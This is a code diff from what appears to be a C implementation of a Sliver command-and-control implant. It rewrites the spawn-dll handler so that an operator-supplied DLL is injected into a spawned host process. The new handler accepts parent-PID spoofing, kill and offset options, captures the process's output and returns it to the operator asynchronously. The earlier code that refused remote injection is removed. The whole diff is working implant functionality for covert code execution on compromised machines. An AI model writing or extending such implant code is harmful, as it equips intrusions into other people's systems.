@@ -2418,22 +2418,24 @@ static int handle_ssh_command(const sliver_envelope_t *req, sliver_buf_t *out) {
   return -2; /* the worker answers with the request envelope id */
 }
 
-int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
-  /* SpawnDllReq { Data=1, ProcessName=2, Args=4, Response=9, ProcessArgs=11 }
-
-   * Data is the library to load and it is what gets loaded now; before v0.28 W2 this handler ignored
-   * the request and self-loaded a hardcoded file name.
-   * ProcessName / Args / ProcessArgs describe the *remote* case (inject into another process). This
-   * implant cannot do that, and answering "ok" after a self-load would leave the operator believing
-   * the DLL ran in the target - so it is refused explicitly instead. */
+static int run_spawndll_command(const sliver_envelope_t *req, sliver_buf_t *out) {
   const unsigned char *data = NULL;
   size_t data_len = 0;
   char process_name[256];
   char args[512];
   char process_args[512];
-  char path[512];
+  size_t args_len = 0;
+  size_t pargs_len = 0;
+  uint32_t ppid = 0;
+  uint32_t offset = 0;
+  int kill = 0;
   sliver_reader_t r;
   uint32_t field, wire;
+  sliver_buf_t captured;
+  sliver_buf_t errbuf;
+  sliver_sideload_req_t sreq;
+  uint32_t pid = 0;
+  uint32_t status = 0;
   int rc;
 
   process_name[0] = 0;
@@ -2441,73 +2443,160 @@ int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
   process_args[0] = 0;
   sliver_reader_init(&r, req->data, req->data_len);
   while (sliver_reader_next(&r, &field, &wire) == 0) {
-    char *dst = NULL;
-    size_t cap = 0;
-    if (wire != 2) {
-      if (sliver_reader_skip(&r, wire) != 0) {
-        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
-      }
-      continue;
-    }
-    if (field == 1) {
+    if (field == 1 && wire == 2) {
       if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
-        return sliver_empty_response_encode(out, "spawn-dll: malformed Data");
+        return sliver_empty_response_encode(out, "spawndll: malformed Data");
       }
       continue;
     }
-    switch (field) {
-      case 2: dst = process_name; cap = sizeof(process_name); break;
-      case 4: dst = args; cap = sizeof(args); break;
-      case 11: dst = process_args; cap = sizeof(process_args); break;
-      default: break;
-    }
-    if (dst == NULL) {
-      if (sliver_reader_skip(&r, wire) != 0) {
-        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
-      }
-      continue;
-    }
-    {
-      size_t n = 0;
+    if (wire == 2) {
       const uint8_t *bytes = NULL;
-      if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
-        return sliver_empty_response_encode(out, "spawn-dll: malformed request");
+      size_t n = 0;
+      if ((field == 2 || field == 4 || field == 11) &&
+          sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return sliver_empty_response_encode(out, "spawndll: malformed request");
       }
-      if (n >= cap) {
-        n = cap - 1;
+      if (field == 2) {
+        if (n >= sizeof(process_name)) n = sizeof(process_name) - 1;
+        memcpy(process_name, bytes, n);
+        process_name[n] = 0;
+        continue;
       }
-      memcpy(dst, bytes, n);
-      dst[n] = 0;
+      if (field == 4 || field == 11) {
+        char *dst = field == 4 ? args : process_args;
+        size_t cap = field == 4 ? sizeof(args) : sizeof(process_args);
+        size_t *used = field == 4 ? &args_len : &pargs_len;
+        if (*used > 0 && *used + 1 < cap) {
+          dst[(*used)++] = ' ';
+        }
+        if (n >= cap - *used) n = cap > *used + 1 ? cap - *used - 1 : 0;
+        if (n > 0) {
+          memcpy(dst + *used, bytes, n);
+          *used += n;
+        }
+        dst[*used] = 0;
+        continue;
+      }
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "spawndll: malformed request");
+      }
+      continue;
     }
-  }
-  if (process_name[0] != 0) {
-    LOG_WARN("spawn-dll: remote injection into '%s' is not supported", process_name);
-    return sliver_empty_response_encode(
-        out, "spawn-dll: injecting into another process is not implemented "
-             "(ProcessName must be empty for a self-load)");
+    if (wire == 0) {
+      uint64_t v = 0;
+      if (sliver_reader_varint(&r, &v) != 0) {
+        return sliver_empty_response_encode(out, "spawndll: malformed request");
+      }
+      if (field == 3) {
+        offset = (uint32_t)v;
+      } else if (field == 5) {
+        kill = v != 0;
+      } else if (field == 10) {
+        ppid = (uint32_t)v;
+      }
+      continue;
+    }
+    if (sliver_reader_skip(&r, wire) != 0) {
+      return sliver_empty_response_encode(out, "spawndll: malformed request");
+    }
   }
   if (data == NULL || data_len == 0) {
-    return sliver_empty_response_encode(out, "spawn-dll: Data is required");
+    return sliver_empty_response_encode(out, "spawndll: Data is required");
   }
-  if (sliver_temp_write(".dll", data, data_len, path, sizeof(path)) != 0) {
-    /* Name the directory and the errno: "cannot write" alone made an earlier failure impossible to
-     * diagnose from the operator side. */
-    char dir[512];
-    char err[640];
-    (void)sliver_temp_dir(dir, sizeof(dir));
-    (void)snprintf(err, sizeof(err), "spawn-dll: cannot write the library to %s (errno %d)", dir,
-                   errno);
-    return sliver_empty_response_encode(out, err);
+  if (process_name[0] == 0) {
+    return sliver_empty_response_encode(out, "spawndll: ProcessName is required");
   }
-  rc = sliver_dll_load(path, NULL);
-  (void)remove(path);
-  if (rc < 0) {
-    char err[160];
-    (void)snprintf(err, sizeof(err), "spawn-dll: cannot load the payload (%d)", -rc);
-    return sliver_empty_response_encode(out, err);
+  memset(&sreq, 0, sizeof(sreq));
+  sreq.process_name = process_name;
+  sreq.process_args = process_args;
+  sreq.args = args;
+  sreq.ppid = ppid;
+  sreq.kill = kill;
+  sreq.offset = offset;
+  sreq.data = data;
+  sreq.data_len = data_len;
+  sliver_buf_init(&captured);
+  sliver_buf_init(&errbuf);
+  rc = sliver_spawndll_run(&sreq, &captured, &errbuf, &pid, &status);
+  if (rc == SLIVER_SIDELOAD_UNSUPPORTED) {
+    sliver_buf_free(&captured);
+    sliver_buf_free(&errbuf);
+    return sliver_empty_response_encode(out, "spawndll: not implemented on this platform");
   }
-  LOG_DEBUG("spawn-dll: self-loaded %u bytes from %s", (unsigned)data_len, path);
-  return sliver_empty_response_encode(out, NULL);
+  if (rc != SLIVER_SIDELOAD_OK || errbuf.len > 0) {
+    char msg[512];
+    size_t n = errbuf.len < sizeof(msg) - 1 ? errbuf.len : sizeof(msg) - 1;
+    if (n > 0) {
+      memcpy(msg, errbuf.data, n);
+    }
+    msg[n] = 0;
+    sliver_buf_free(&captured);
+    sliver_buf_free(&errbuf);
+    return sliver_empty_response_encode(out, n > 0 ? msg : "spawndll: could not start the host process");
+  }
+  LOG_DEBUG("rpc: spawndll ran in pid %u (status %u, %u bytes)", (unsigned)pid, (unsigned)status,
+            (unsigned)captured.len);
+  if (captured.len > 0) {
+    (void)sliver_buf_put_bytes(out, 1, captured.data, captured.len);
+  }
+  sliver_buf_free(&captured);
+  sliver_buf_free(&errbuf);
+  return 0;
+}
+
+typedef struct {
+  uint8_t *data;
+  size_t len;
+  int64_t envelope_id;
+} spawndll_job_t;
+
+static void spawndll_worker(void *arg) {
+  spawndll_job_t *job = (spawndll_job_t *)arg;
+  sliver_envelope_t req;
+  sliver_buf_t out;
+
+  memset(&req, 0, sizeof(req));
+  req.id = job->envelope_id;
+  req.data = job->data;
+  req.data_len = job->len;
+  sliver_buf_init(&out);
+  if (run_spawndll_command(&req, &out) != 0) {
+    sliver_buf_free(&out);
+    sliver_buf_init(&out);
+    (void)sliver_empty_response_encode(&out, "spawndll: failed to encode the response");
+  }
+  (void)sliver_rpc_send_async((uint64_t)job->envelope_id, SLIVER_MSG_SPAWN_DLL, out.data, out.len);
+  sliver_buf_free(&out);
+  free(job->data);
+  free(job);
+}
+
+int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
+  spawndll_job_t *job = (spawndll_job_t *)calloc(1, sizeof(*job));
+  sliver_thread_t *thread;
+
+  (void)out;
+  if (job == NULL) {
+    return -1;
+  }
+  if (req->data_len > 0) {
+    job->data = (uint8_t *)malloc(req->data_len);
+    if (job->data == NULL) {
+      free(job);
+      return -1;
+    }
+    memcpy(job->data, req->data, req->data_len);
+  }
+  job->len = req->data_len;
+  job->envelope_id = req->id;
+  thread = sliver_thread_create(spawndll_worker, job);
+  if (thread == NULL) {
+    free(job->data);
+    free(job);
+    return -1;
+  }
+  sliver_thread_detach(thread);
+  return -2; /* the worker answers with the request envelope id */
 }
 
 
